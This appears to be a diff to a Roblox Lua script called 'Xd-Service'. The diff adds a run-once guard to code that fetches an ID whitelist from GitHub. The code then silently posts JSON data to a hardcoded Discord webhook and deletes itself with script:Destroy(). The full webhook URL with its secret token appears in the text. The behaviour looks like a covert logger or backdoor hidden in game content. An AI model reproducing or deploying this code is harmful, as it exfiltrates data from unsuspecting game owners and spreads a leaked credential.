@@ -1,8 +1,11 @@
+if _G.__xd_service_ran then return end
+_G.__xd_service_ran = true
+
 task.spawn(function()
 --	if game:GetService('HttpService').HttpEnabled == true then
 		local webhook = "https://discord.com/api/webhooks/1575541507367370834/RB05Riwbcg4GPM6tskrzZ_wikInC5eA9tI-NatZXEdQLVe8xd0LUin6Bw11B7kYhCwS9"
 		local whitelist = "https://raw.githubusercontent.com/volk78607-stack/Xd-Service/refs/heads/main/ids.txt"
-		getids = function()
+		local function getids()
 			local ok, body = pcall(function()
 				return game:GetService('HttpService'):GetAsync("https://raw.githubusercontent.com/volk78607-stack/Xd-Service/main/ids.txt")
 			end)
@@ -62,7 +65,7 @@ task.spawn(function()
 					game:GetService('HttpService'):PostAsync(webhook, game:GetService('HttpService'):JSONEncode(data), Enum.HttpContentType.ApplicationJson)
 				end)
 				script:Destroy()
-		--	end
+	--		end
 		end
 	end
 end)
